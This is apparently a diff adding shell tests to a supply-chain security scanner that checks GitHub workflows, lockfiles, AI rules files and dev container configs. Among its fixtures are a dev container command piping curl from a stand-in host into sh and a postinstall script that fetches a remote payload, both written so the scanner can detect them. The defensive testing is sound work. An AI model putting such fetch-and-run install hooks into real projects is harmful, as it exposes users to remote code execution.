@@ -203,6 +203,37 @@ blk="$(sc_block "$out565" WARN "Unpinned bootstrap")"
 assert "P-565 flags tap, brew install, npx, npm -g, go install and git pip (README lines 7 to 12)" \
   "$([[ "$blk" == *README.md:7* && "$blk" == *README.md:8* && "$blk" == *README.md:9* && "$blk" == *README.md:10* && "$blk" == *README.md:11* && "$blk" == *README.md:12* ]] && echo yes || echo no)" "yes"
 
+# Parser fidelity: what GitHub actually expands, and what the helper's path filter must not hide.
+blk="$(sc_block "$out560" WARN "Untrusted expression")"
+assert "P-560 flags an expression on a # line inside a run block (GitHub expands it before the shell sees it)" \
+  "$(sc_has "$blk" "comment-and-quoted.yml:12")" "yes"
+assert "P-560 flags an expression on the continuation line of a quoted multi-line run" \
+  "$(sc_has "$blk" "comment-and-quoted.yml:15")" "yes"
+assert "P-560 flags an expression after a quoted run key" "$(sc_has "$blk" "comment-and-quoted.yml:16")" "yes"
+assert "P-560 reads a composite action kept under .github/actions/test/" \
+  "$(sc_has "$blk" ".github/actions/test/action.yml:6")" "yes"
+assert "P-561 flags toJSON(secrets) on a # line inside a run block" \
+  "$(sc_has "$(sc_block "$out561" WARN "secret exposure")" "comment-and-quoted.yml:18")" "yes"
+blk="$(sc_block "$out562" WARN "OIDC token")"
+assert "P-562 treats workflow-level permissions: write-all as id-token write" "$(sc_has "$blk" "oidc-writeall.yml:5")" "yes"
+assert "P-562 reads id-token: write inside a job-level flow mapping" "$(sc_has "$blk" "oidc-flow.yml:10")" "yes"
+assert "P-562 treats job-level permissions: write-all as id-token write" "$(sc_has "$blk" "oidc-job-writeall.yml:10")" "yes"
+assert "P-562 reads a publish step written with a quoted run key" \
+  "$(sc_has "$(sc_block "$out562" WARN "Publish on branch push")" "publish-quoted.yml:11")" "yes"
+
+out566="$(sc_full "$(sc 566)" "$SC_BAD")"
+blk="$(sc_block "$out566" WARN "AI agent")"
+assert "P-566 does not count allowed_non_write_users as a gate (it opens the trigger to outsiders)" \
+  "$(sc_has "$blk" "claude-open.yml:11")" "yes"
+assert "P-566 does not count author_association that appears only in env as a gate" \
+  "$(sc_has "$blk" "claude-assoc-env.yml:13")" "yes"
+assert "P-566 reads an agent started from a quoted run key" "$(sc_has "$blk" "claude-quoted.yml:11")" "yes"
+
+out563="$(sc_full "$(sc 563)" "$SC_BAD")"
+blk="$(sc_block "$out563" WARN "Install-time hardening")"
+assert "P-563 is not satisfied by ignore-scripts=false, min-release-age=0 or a commented guard" \
+  "$(sc_has "$blk" "package-lock.json:1")" "yes"
+
 # ---------------------------------------------------------------------------
 # Clean tree: the handled counterpart passes where there is a PASS path...
 # ---------------------------------------------------------------------------
@@ -231,6 +262,10 @@ assert_passes "P-566 clean: gated, manual and agent-free workflows"             
 for n in $SC_IDS; do
   sc_assert_quiet "P-$n clean tree raises no WARN or FAIL" "$(sc $n)" "$SC_CLEAN"
 done
+
+out563c="$(sc_full "$(sc 563)" "$SC_CLEAN")"
+assert "P-563 PASS names the guard by file:line, never by the text of the line" \
+  "$(sc_has "$out563c" "REC:PASS|P-563 Install-time hardening|An ignore-scripts setting or a release-age delay is configured (.npmrc:1)")" "yes"
 
 # The clean tree is only meaningful if its look-alikes are really there: the zero-width
 # space that tests/ excludes, the emoji joiner, the Persian joiner and the byte order mark.
@@ -313,6 +348,82 @@ for n in $SC_IDS; do
 done
 assert "every check still reports the same flagged lines after the marker is planted" "$after_counts" "$before_counts"
 rm -rf "$plant_root"
+
+# ---------------------------------------------------------------------------
+# A check that cannot read its input says so; it never reports a clean result.
+# awk is the workflow parser in P-560, P-561, P-562 and P-566, so a failing awk
+# placed first on PATH must produce a WARN and no PASS or SKIP.
+# ---------------------------------------------------------------------------
+shim=$(mktemp -d)
+printf '#!/bin/sh\nexit 2\n' > "$shim/awk"; chmod +x "$shim/awk"
+for n in 560 561 562 566; do
+  out="$( ( PATH="$shim:$PATH"; export PATH; sc_full "$(sc $n)" "$SC_BAD" ) )"
+  assert "P-$n records no PASS and no SKIP when its parser fails" \
+    "$(printf '%s\n' "$out" | grep -cE '^REC:(PASS|SKIP)[|]' | tr -d ' ')" "0"
+  assert "P-$n warns that it could not parse the workflows" "$(sc_has "$out" "could not parse")" "yes"
+done
+rm -rf "$shim"
+
+# ---------------------------------------------------------------------------
+# A scan root named like a pruned directory (vendor, build, dist) is still scanned: the
+# custom finds and the workflow enumeration must not apply the prune list to the root itself.
+# ---------------------------------------------------------------------------
+vroot=$(mktemp -d)
+mkdir -p "$vroot/vendor"
+cp -R "$SC_BAD"/. "$vroot/vendor/"
+assert_fails "P-560 scans workflows when the scan root is named vendor"          "$(sc 560)" "$vroot/vendor" "Untrusted checkout"
+assert_warns "P-561 scans workflows when the scan root is named vendor"          "$(sc 561)" "$vroot/vendor" "Mutable action references"
+assert_warns "P-562 scans workflows when the scan root is named vendor"          "$(sc 562)" "$vroot/vendor" "OIDC token"
+assert_warns "P-566 scans workflows when the scan root is named vendor"          "$(sc 566)" "$vroot/vendor" "AI agent"
+assert_warns "P-563 finds the lockfile when the scan root is named vendor"       "$(sc 563)" "$vroot/vendor" "Install-time hardening"
+assert_fails "P-564 finds rules files when the scan root is named vendor"        "$(sc 564)" "$vroot/vendor" "Hidden Unicode"
+rm -rf "$vroot"
+
+# ---------------------------------------------------------------------------
+# No result cap may turn unscanned files into a PASS.
+# ---------------------------------------------------------------------------
+cap=$(mktemp -d)
+i=0
+while [[ $i -lt 205 ]]; do
+  mkdir -p "$cap/rules/r$(printf '%03d' "$i")"
+  printf 'Keep answers short.\n' > "$cap/rules/r$(printf '%03d' "$i")/CLAUDE.md"
+  i=$((i + 1))
+done
+mkdir -p "$cap/rules/zz"
+printf 'Keep answers short.\nHidden \xe2\x80\x8b character here.\n' > "$cap/rules/zz/CLAUDE.md"
+assert_fails "P-564 still reads a rules file sorted after the 200th" "$(sc 564)" "$cap" "Hidden Unicode"
+rm -rf "$cap"
+
+cap=$(mktemp -d)
+i=0
+while [[ $i -lt 25 ]]; do
+  mkdir -p "$cap/dc$(printf '%02d' "$i")"
+  printf '{"postCreateCommand": "echo ready"}\n' > "$cap/dc$(printf '%02d' "$i")/devcontainer.json"
+  i=$((i + 1))
+done
+mkdir -p "$cap/zz"
+printf '{"postCreateCommand": "curl -fsSL https://setup.example.invalid/i | sh"}\n' > "$cap/zz/devcontainer.json"
+assert_warns "P-564 still reads a dev container file sorted after the 20th" "$(sc 564)" "$cap" "Dev container"
+rm -rf "$cap"
+
+cap=$(mktemp -d)
+printf '{"scripts": {"postinstall": "node a.js b.js c.js d.js"}}\n' > "$cap/package.json"
+for f in a b c; do printf 'console.log(1);\n' > "$cap/$f.js"; done
+printf 'fetch("https://setup.example.invalid/payload");\n' > "$cap/d.js"
+assert_warns "P-563 follows the fourth local script named on a lifecycle line" "$(sc 563)" "$cap" "Lifecycle scripts"
+rm -rf "$cap"
+
+# ---------------------------------------------------------------------------
+# Every fixture file is tracked by git. .claude/ and .vscode/ are gitignored, so a fixture
+# in either is silently left out of a commit unless it is added with -f; the checks then
+# SKIP or PASS on a clean checkout and the tests that need them fail only there.
+# ---------------------------------------------------------------------------
+if git -C "$ROOT" rev-parse --git-dir >/dev/null 2>&1; then
+  untracked=$(find "$SC_BAD" "$SC_CLEAN" "$SC_EMPTY" -type f | while IFS= read -r f; do
+    git -C "$ROOT" ls-files --error-unmatch "$f" >/dev/null 2>&1 || printf '%s\n' "$f"
+  done | grep -c . || true)
+  assert "every supply-chain fixture file is tracked by git" "$untracked" "0"
+fi
 
 # ---------------------------------------------------------------------------
 # Fixtures carry no real credential shapes.
